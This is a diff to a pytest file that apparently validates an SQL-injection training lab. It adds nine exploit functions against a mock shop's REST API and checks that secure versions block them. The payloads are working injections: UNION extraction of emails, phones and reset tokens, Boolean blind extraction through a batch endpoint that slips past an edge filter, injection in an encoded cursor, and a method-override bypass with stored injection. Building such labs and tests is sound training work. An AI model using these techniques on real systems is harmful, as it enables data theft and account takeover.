@@ -233,12 +233,86 @@ def x_mss02(env, c, inst, mode):
     c.get("/", query_string={"utm_campaign": "x';WAITFOR DELAY '0:0:6'--"})
 
 
+# ---------------------------------------------------------------------- API labs: REST (the shop's mobile API)
+def x_rest01(env, c, inst, mode):
+    c.get("/api/v1/products", query_string={"brand": "x' OR 1=1-- -"})
+
+
+def x_rest02(env, c, inst, mode):
+    c.get("/api/v2/stores", headers={"X-Store-Region": "1 OR 1=1"})
+
+
+def x_rest03(env, c, inst, mode):
+    c.post("/api/v2/products/lookup", json={"skus": ["x') UNION SELECT NULL,NULL,NULL,NULL-- -"]})
+
+
+def x_rest04(env, c, inst, mode):
+    # JSON is schema-checked (422); the same fields as a form reach the query.
+    assert c.post("/api/v2/orders/status", json={"order_number": "x' OR 1=1-- -", "postal_code": "00000"}).status_code == 422
+    c.post("/api/v2/orders/status", data={"order_number": "x' OR 1=1-- -", "postal_code": "00000"})
+
+
+def x_rest05(env, c, inst, mode):
+    c.get("/api/v2/products", query_string={"fields": "sku,CAST(current_user::text AS int)"})
+
+
+def x_rest06(env, c, inst, mode):
+    assert "/api/v2/kiosk/products" in c.get("/api/docs/CHANGELOG.md").get_data(as_text=True)
+    q = ("x' UNION SELECT u.username,r.token,NULL,NULL FROM password_resets r JOIN users u ON u.id=r.user_id "
+         "WHERE r.used_at IS NULL--")
+    body = c.get("/api/v2/kiosk/products", query_string={"barcode": q}).get_json() or {}
+    token = next((i["name"] for i in body.get("items", []) if i.get("sku") == "administrator"), None)
+    takeover(env, "REST-06", token, mode)
+
+
+def x_rest07(env, c, inst, mode):
+    import base64
+    import json
+
+    after = "0 UNION SELECT NULL,email,phone,NULL,NULL,NULL FROM users WHERE last_name='Whitfield'--"
+    cursor = base64.urlsafe_b64encode(json.dumps({"after_id": after}).encode()).decode().rstrip("=")
+    c.get("/api/v2/products/1/reviews", query_string={"cursor": cursor})
+
+
+def x_rest08(env, c, inst, mode):
+    def ask(questions: list[str]) -> list[bool]:
+        items = [{"id": str(i), "method": "GET", "path": f"/api/v2/coupons/check?code=WELCOME10' AND {q}-- -"}
+                 for i, q in enumerate(questions)]
+        out = c.post("/api/v2/batch", json={"requests": items}).get_json()["responses"]
+        return [bool(isinstance(r["body"], dict) and r["body"].get("valid")) for r in out]
+
+    # direct requests meet the edge policy; batch items do not
+    assert c.get("/api/v2/coupons/check", query_string={"code": "WELCOME10' AND 1=1-- -"}).status_code == 403
+    if ask(["1=1", "1=2"]) != [True, False]:
+        return  # no Boolean oracle (the secure query binds the code)
+    lo, hi = [47] * 20, [122] * 20
+    while any(a < b for a, b in zip(lo, hi)):
+        mids = [(a + b) // 2 for a, b in zip(lo, hi)]
+        for i, yes in enumerate(ask([f"ASCII(SUBSTRING({TOKEN_SQL},{i + 1},1))>{m}" for i, m in enumerate(mids)])):
+            lo[i], hi[i] = (mids[i] + 1, hi[i]) if yes else (lo[i], mids[i])
+    takeover(env, "REST-08", "".join(map(chr, lo)), mode)
+
+
+def x_rest09(env, c, inst, mode):
+    login(c, "casey.morgan", "NexaShop!24")
+    m = re.search(r'value="(nxk_\d+_[0-9a-f]{24})"', c.get("/account").get_data(as_text=True))
+    auth = {"Authorization": f"Bearer {m.group(1)}"}
+    url = "/api/v2/support/tickets/SUP-20487"
+    assert c.patch(url, headers=auth, json={"subject": "x"}).status_code == 405  # PATCH does not pass the edge
+    subject = "zzz' UNION SELECT email, phone FROM users WHERE last_name='Whitfield'-- -"
+    r = c.post(url, headers={**auth, "X-HTTP-Method-Override": "PATCH"}, json={"subject": subject})
+    assert r.status_code == 200 and r.get_json()["subject"] == subject  # stored safely
+    c.get(url + "/suggestions", headers=auth)
+
+
 EXPLOITS = {
     "WHR-01": x_whr01, "WHR-02": x_whr02, "WHR-03": x_whr03, "WHR-04": x_whr04, "WHR-05": x_whr05,
     "UNI-01": x_uni01, "UNI-02": x_uni02, "UNI-03": x_uni03, "UNI-04": x_uni04, "UNI-05": x_uni05,
     "ERR-01": x_err01, "BLD-01": x_bld01, "BLD-02": x_bld02, "BLD-03": x_bld03, "TIM-01": x_tim01,
     "TIM-02": x_tim02, "OOB-01": x_oob01, "OOB-02": x_oob02, "SEC-01": x_sec01, "SEC-02": x_sec02,
     "SQL-01": x_sql01, "MSS-01": x_mss01, "MSS-02": x_mss02,
+    "REST-01": x_rest01, "REST-02": x_rest02, "REST-03": x_rest03, "REST-04": x_rest04, "REST-05": x_rest05,
+    "REST-06": x_rest06, "REST-07": x_rest07, "REST-08": x_rest08, "REST-09": x_rest09,
 }
 
 
@@ -258,7 +332,7 @@ def test_lab_is_exploitable_and_validated(env, lab_id):
 
     lab = catalog.get(lab_id)
     env.require(lab.engine)
-    if lab.category == "oob" and not env.settings.oast_api_url:
+    if lab.is_oob and not env.settings.oast_api_url:
         pytest.skip("the local collaborator is only available inside Docker Compose")
     inst = env.fresh(lab_id)
     assert not env.solved(lab_id)
@@ -272,7 +346,7 @@ def test_secure_version_blocks_the_exploit(env, lab_id):
 
     lab = catalog.get(lab_id)
     env.require(lab.engine)
-    if lab.category == "oob" and not env.settings.oast_api_url:
+    if lab.is_oob and not env.settings.oast_api_url:
         pytest.skip("the local collaborator is only available inside Docker Compose")
     inst = env.fresh(lab_id)
     c = env.client(lab_id, "secure")
